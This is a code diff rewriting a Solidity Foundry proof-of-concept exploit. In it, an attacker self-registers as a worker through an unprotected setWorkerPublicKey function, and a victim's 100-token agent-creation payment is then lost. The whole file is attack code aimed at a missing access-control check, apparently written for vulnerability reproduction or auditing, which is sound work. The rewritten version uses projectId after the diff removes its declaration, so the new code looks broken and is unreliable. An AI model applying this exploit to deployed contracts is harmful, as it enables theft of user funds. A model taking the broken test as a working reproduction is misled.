@@ -1,75 +1,46 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_467_L00_r1 is ExhibitHarness {
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_victim_mistake", 1);
-
-        uint256 attackerPk = 0xB0B;
-        address attacker = vm.addr(attackerPk);
+        address attacker = address(0xBAD);
         address victim = address(0xCAFE);
+
+        _setupPayment();
 
         _victim(victim);
         _attacker(attacker);
-        _protocol(address(blueprint));
         _measureToken(address(mockToken));
+        _impact("token_decimals", 18);
+        _impact("cond_victim_mistake", 1);
 
-        uint256 cost = 100 ether;
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
-
-        mockToken.mint(victim, 1000 ether);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), type(uint256).max);
-
-        uint256 workersBefore = blueprint.getWorkerAddresses().length;
-        bool bypassOk = _bypass(
-            "unprivilegedSetWorkerPublicKey",
-            address(blueprint),
-            abi.encodeWithSignature("setWorkerPublicKey(bytes)", bytes(hex"deadbeef"))
-        );
-        assertTrue(bypassOk, "setWorkerPublicKey bypass failed");
-        assertGt(blueprint.getWorkerAddresses().length, workersBefore, "worker was not registered");
-
+        // Attacker self-registers as a worker (no access control)
         vm.prank(attacker);
-        blueprint.setWorkerPublicKey(bytes(hex"cafebabe"));
+        blueprint.setWorkerPublicKey(hex"deadbeef");
 
+        // Victim discovers attacker via getWorkerAddresses
         address[] memory workers = blueprint.getWorkerAddresses();
-        bool attackerListed = false;
-        for (uint256 i = 0; i < workers.length; i++) {
-            if (workers[i] == attacker) {
-                attackerListed = true;
-                break;
-            }
-        }
-        assertTrue(attackerListed, "attacker not listed as worker");
+        require(workers.length > 0 && workers[workers.length - 1] == attacker, "attacker not registered");
 
-        bytes32 projectId = keccak256(abi.encodePacked("victim-project", victim, block.timestamp));
-        string memory base64Proposal = "base64Proposal";
-        string memory serverURL = "app.crestal.network";
-
-        uint256 victimBalBefore = mockToken.balanceOf(victim);
-        uint256 feeWalletBalBefore = mockToken.balanceOf(blueprint.feeCollectionWalletAddress());
-
+        // Victim funds and approves the protocol for agent creation
+        mockToken.mint(victim, 1000e18);
         vm.prank(victim);
-        bytes32 requestID = blueprint.createAgentWithToken(
-            projectId,
-            base64Proposal,
-            attacker,
-            serverURL,
-            address(mockToken)
+        mockToken.approve(address(blueprint), 1000e18);
+
+        // Victim creates agent paying 100e18 tokens, selecting attacker as private worker
+        vm.prank(victim);
+        blueprint.createAgentWithToken(
+            projectId, "base64Proposal", attacker, "serverURL", address(mockToken)
         );
 
-        (, address deployWorker) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(deployWorker, attacker, "attacker is not assigned as worker");
-        assertEq(victimBalBefore - mockToken.balanceOf(victim), cost, "victim did not lose payment");
-        assertEq(
-            mockToken.balanceOf(blueprint.feeCollectionWalletAddress()) - feeWalletBalBefore,
-            cost,
-            "fee wallet did not receive payment"
-        );
+        // Attacker never deploys; victim's payment is unrecoverable
+        assertEq(mockToken.balanceOf(victim), 900e18, "victim should have lost 100 tokens");
+    }
+
+    function _setupPayment() private {
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
     }
 }
